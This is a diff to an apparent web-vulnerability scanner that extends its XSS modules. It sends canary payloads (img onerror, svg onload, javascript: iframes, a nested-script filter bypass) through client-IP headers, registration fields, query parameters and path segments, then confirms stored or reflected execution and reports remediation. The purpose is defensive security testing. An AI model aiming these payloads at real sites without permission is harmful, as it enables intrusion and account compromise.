@@ -425,7 +425,8 @@ class HeaderXSS(AttackModule):
         auth = sess.auth_headers if sess else {}
         canary = _canary("zdh")
         payload = f'<img src=x onerror={canary}>'
-        targets = {f"{base}/", f"{base}/rest/saveLoginIp"}
+        targets = {f"{base}/", f"{base}/rest/saveLoginIp",
+                   f"{base}/rest/user/whoami", f"{base}/profile"}
         for ep in ctx.endpoints[:12]:
             targets.add(f"{base}/" + ep.strip("/").split("?")[0])
         for url in sorted(targets):
@@ -433,6 +434,8 @@ class HeaderXSS(AttackModule):
                 **auth,
                 "True-Client-IP": payload,
                 "X-Forwarded-For": payload,
+                "X-Real-IP": payload,
+                "X-Client-IP": payload,
             })
             if resp is None:
                 continue
@@ -461,6 +464,49 @@ class HeaderXSS(AttackModule):
             # the profile/admin page executes it. Raw storage + served = the
             # same sink as a stored XSS, reached via an HTTP header.
             if not _is_html(resp) and resp.status_code == 200 and _raw_reflected(resp.text, payload):
+                # Field-to-sink proof: which JSON field carries the payload,
+                # and does the served JS render that field through an HTML
+                # sink? Raw storage + a rendering sink for that exact field
+                # is executable stored XSS, not a guess.
+                field = None
+                try:
+                    data = resp.json()
+                    stack = [data]
+                    while stack and field is None:
+                        cur = stack.pop()
+                        if isinstance(cur, dict):
+                            for k, v in cur.items():
+                                if isinstance(v, str) and payload in v:
+                                    field = k
+                                    break
+                                stack.append(v)
+                        elif isinstance(cur, list):
+                            stack.extend(cur)
+                except Exception:
+                    pass
+                sink_ev = None
+                if field:
+                    from .browser import fetch_js_bundles, js_sink_evidence
+                    sink_ev = js_sink_evidence(
+                        fetch_js_bundles(ctx.client, base), field=field)
+                if sink_ev:
+                    findings.append(Finding(confidence="confirmed",
+                        title="HTTP-header XSS — stored client-IP rendered via HTML sink (confirmed)",
+                        severity="high", category="xss", endpoint=url,
+                        description=(
+                            f"The client-IP header payload is stored raw in the "
+                            f"`{field}` field served by `{url}`, and the "
+                            f"application's own JavaScript renders `{field}` "
+                            f"through `{sink_ev['sink']}` ({sink_ev['url']}) — "
+                            "stored XSS delivered entirely through an HTTP header."),
+                        remediation="HTML-encode IP-derived fields on render; validate header values server-side.",
+                        evidence=Evidence(method="GET", url=url,
+                                          status=resp.status_code,
+                                          request_headers={"True-Client-IP": payload},
+                                          response_headers=dict(resp.headers),
+                                          response_body=resp.text),
+                        tags=["xss", "http-header-xss", "stored"]))
+                    return findings
                 findings.append(Finding(confidence="suspected", 
                     title="HTTP-header XSS — client-IP stored and served raw (rendering unverified)",
                     severity="medium",
@@ -570,7 +616,67 @@ class ApiStoredXSS(AttackModule):
                     tags=["xss", "stored-xss", "api-only-xss", "single-use"],
                 ))
                 return findings
+        # Client-side-only validation: registration/profile fields the
+        # frontend sanitizes but the API stores raw.
+        hit = self._client_side_field_xss(ctx, base, headers)
+        if hit is not None:
+            findings.append(hit)
         return findings
+
+    def _client_side_field_xss(self, ctx, base, headers):
+        canary = _canary("zdcs")
+        payloads = [
+            ("username", f"<img src=x onerror={canary}>"),
+            ("name", f"<svg onload={canary}>"),
+            ("email", f"<iframe src=\"javascript:{canary}\">@{canary}.invalid"),
+            ("username", f"<<script>script>{canary}<</script>/script>"),
+        ]
+        endpoints: list[str] = []
+        for sink in ctx.surface:
+            path = "/" + str(sink.get("path", "")).strip("/")
+            if re.search(r"register|signup|sign-up|/users$", path, re.I) \
+                    and path not in endpoints:
+                endpoints.append(path)
+        for path in ("/api/Users", "/rest/user/register", "/api/register",
+                     "/register"):
+            if path not in endpoints:
+                endpoints.append(path)
+        for path in endpoints[:5]:
+            url = base + path
+            for field, payload in payloads:
+                body = {"email": f"{canary}@example.invalid",
+                        "password": "Zd-Passw0rd-123",
+                        "passwordRepeat": "Zd-Passw0rd-123",
+                        "username": canary, "name": canary, field: payload,
+                        "securityQuestion": {"id": 1},
+                        "securityAnswer": canary}
+                resp = ctx.client.post(url, json=body, headers=headers)
+                if resp is None or resp.status_code not in (200, 201):
+                    continue
+                # Read back through a distinct request: collection, then
+                # identity endpoints. Raw payload there = stored, not echoed.
+                for read_url in (url, base + "/rest/user/whoami",
+                                 base + "/api/Users"):
+                    r2 = ctx.client.get(read_url, headers=headers)
+                    if r2 is not None and payload in (r2.text or ""):
+                        return Finding(confidence="confirmed",
+                            title="Client-side XSS protection bypass — registration field stores active payload via API (confirmed)",
+                            severity="high", category="xss", endpoint=url,
+                            description=(
+                                f"The `{field}` field accepted an active HTML "
+                                f"payload through the API and `{read_url}` "
+                                "serves it back raw — validation exists only "
+                                "in the client, so stored XSS reaches every "
+                                "client rendering this field."),
+                            remediation="Validate and encode user fields server-side; never rely on frontend sanitization.",
+                            evidence=Evidence(method="POST", url=url,
+                                              status=resp.status_code,
+                                              request_body=json.dumps({field: payload}),
+                                              response_headers=dict(resp.headers),
+                                              response_body=(r2.text or "")[:600]),
+                            tags=["xss", "stored-xss",
+                                  "client-side-xss-protection", "single-use"])
+        return None
 
 
 # ---------------------------------------------------------------------------
@@ -1097,42 +1203,130 @@ class AuthenticatedSSTI(AttackModule):
 # ---------------------------------------------------------------------------
 
 
+
+def _executable_context(body: str, payload: str) -> bool:
+    """Payload occurrence outside comments/textarea/title (non-executing
+    contexts where raw reflection alone does not run script)."""
+    idx = body.find(payload)
+    if idx < 0:
+        return False
+    before = body[:idx].lower()
+    for open_tag, close_tag in (("<!--", "-->"), ("<textarea", "</textarea"),
+                                ("<title", "</title")):
+        if before.rfind(open_tag) > before.rfind(close_tag):
+            return False
+    return True
+
+
 @register
 class ReflectedXSSHTML(AttackModule):
     name = "reflected_xss_html"
-    description = "Reflected XSS confirmed by unescaped script canary in text/html."
+    description = ("Reflected XSS: context-aware payloads in query params "
+                   "and path segments, CSP-aware confirmation.")
     category = "xss"
     owasp = ["A03"]
     default_severity = "high"
 
     def run(self, ctx: AttackContext) -> list[Finding]:
-        findings: list[Finding] = []
         base = _base(ctx.client)
         canary = _canary("zdr")
-        payload = f"<script>{canary}</script>"
-        for sink in ctx.surface[:20]:
+        payloads = [
+            f"<script>{canary}</script>",
+            f"<img src=x onerror={canary}>",
+            f'"><svg onload={canary}>',
+            f"<iframe src=\"javascript:{canary}\">",
+            f"</script><script>{canary}</script>",
+        ]
+        # Query-param reflection, marker-gated so non-reflecting sinks cost
+        # one request, not one per payload.
+        for sink in ctx.surface[:24]:
             params = list(sink.get("params") or []) or ["q", "search", "id", "query"]
             for param in params[:4]:
-                url = f"{base}{sink['path']}?{urlencode({param: payload})}"
-                resp = ctx.client.get(url)
-                if resp is None or not _is_html(resp):
+                marker_url = f"{base}{sink['path']}?{urlencode({param: canary})}"
+                marker = ctx.client.get(marker_url)
+                if marker is None or canary not in (marker.text or ""):
                     continue
-                if _raw_reflected(resp.text, payload):
-                    findings.append(Finding(confidence="confirmed", 
-                        title="Reflected XSS — unescaped script canary in HTML response (confirmed)",
-                        severity="high",
-                        category="xss",
-                        endpoint=url,
-                        description=(
-                            f"Parameter `{param}` on `{sink['path']}` reflects a raw "
-                            "`<script>` canary into a text/html response — a browser "
-                            "executes it on page load."
-                        ),
-                        remediation="HTML-encode all reflected input; adopt a strict CSP.",
-                        evidence=Evidence(method="GET", url=url, status=resp.status_code,
-                                          response_headers=dict(resp.headers),
-                                          response_body=resp.text),
-                        tags=["xss", "reflected-xss"],
-                    ))
-                    return findings
-        return findings
+                for payload in payloads:
+                    url = f"{base}{sink['path']}?{urlencode({param: payload})}"
+                    hit = self._check(ctx, base, url, payload, canary,
+                                      f"parameter `{param}` on `{sink['path']}`")
+                    if hit is not None:
+                        return [hit]
+        # Path-segment reflection (order/track/status ids reflected by APIs
+        # and rendered by the SPA): marker segment first, then payloads.
+        paths: list[str] = []
+        for raw in list(ctx.endpoints or []) + [s.get("path", "") for s in ctx.surface]:
+            path = "/" + str(raw).strip("/").split("?")[0]
+            if re.search(r"track|order|status|search|product|user|result",
+                         path, re.I) and path not in paths:
+                paths.append(path)
+        for path in paths[:10]:
+            for template in (path + "/{v}", path.rsplit("/", 1)[0] + "/{v}"):
+                marker_url = base + template.format(v=canary)
+                marker = ctx.client.get(marker_url)
+                if marker is None or canary not in (marker.text or ""):
+                    continue
+                for payload in payloads:
+                    url = base + template.format(v=quote(payload, safe=""))
+                    hit = self._check(ctx, base, url, payload, canary,
+                                      f"path segment of `{path}`")
+                    if hit is not None:
+                        return [hit]
+                break
+        return []
+
+    def _check(self, ctx, base, url, payload, canary, where):
+        resp = ctx.client.get(url)
+        if resp is None or not _raw_reflected(resp.text or "", payload):
+            return None
+        if _is_html(resp) and _executable_context(resp.text, payload):
+            from .browser import csp_allows_inline
+            csp = resp.headers.get("Content-Security-Policy") or ""
+            if csp_allows_inline(csp):
+                return Finding(confidence="confirmed",
+                    title="Reflected XSS — unescaped payload in HTML response (confirmed)",
+                    severity="high", category="xss", endpoint=url,
+                    description=(
+                        f"The {where} reflects a raw active payload into a "
+                        "text/html response in an executable context, and "
+                        "the CSP (if any) permits inline script — a browser "
+                        "executes it on page load."),
+                    remediation="HTML-encode all reflected input; adopt a strict CSP.",
+                    evidence=Evidence(method="GET", url=url,
+                                      status=resp.status_code,
+                                      response_headers=dict(resp.headers),
+                                      response_body=resp.text),
+                    tags=["xss", "reflected-xss"])
+            return Finding(confidence="suspected",
+                title="Reflected XSS — raw payload reflected but CSP blocks inline script (suspected)",
+                severity="medium", category="xss", endpoint=url,
+                description=(
+                    f"The {where} reflects a raw active payload into HTML, "
+                    "but the Content-Security-Policy does not allow inline "
+                    "script, so execution is currently blocked."),
+                remediation="HTML-encode all reflected input; keep the strict CSP.",
+                evidence=Evidence(method="GET", url=url, status=resp.status_code,
+                                  response_headers=dict(resp.headers),
+                                  response_body=resp.text),
+                tags=["xss", "reflected-xss", "csp"])
+        # Raw payload in a non-HTML (JSON) response: execution depends on
+        # the client rendering it. Served-JS sink evidence upgrades this
+        # from bare reflection to a credible lead — still not confirmed
+        # without a browser.
+        from .browser import fetch_js_bundles, js_sink_evidence
+        sink_ev = js_sink_evidence(fetch_js_bundles(ctx.client, base))
+        if sink_ev:
+            return Finding(confidence="suspected",
+                title="Reflected XSS — raw payload in API response rendered via HTML sink (suspected)",
+                severity="medium", category="xss", endpoint=url,
+                description=(
+                    f"The {where} reflects a raw active payload in the API "
+                    f"response, and the served JavaScript writes through "
+                    f"`{sink_ev['sink']}` — likely reflected XSS in the "
+                    "client; browser execution was not verified."),
+                remediation="Encode reflected input server-side and on DOM insertion.",
+                evidence=Evidence(method="GET", url=url, status=resp.status_code,
+                                  response_headers=dict(resp.headers),
+                                  response_body=(resp.text or "")[:600]),
+                tags=["xss", "reflected-xss", "json-reflection"])
+        return None
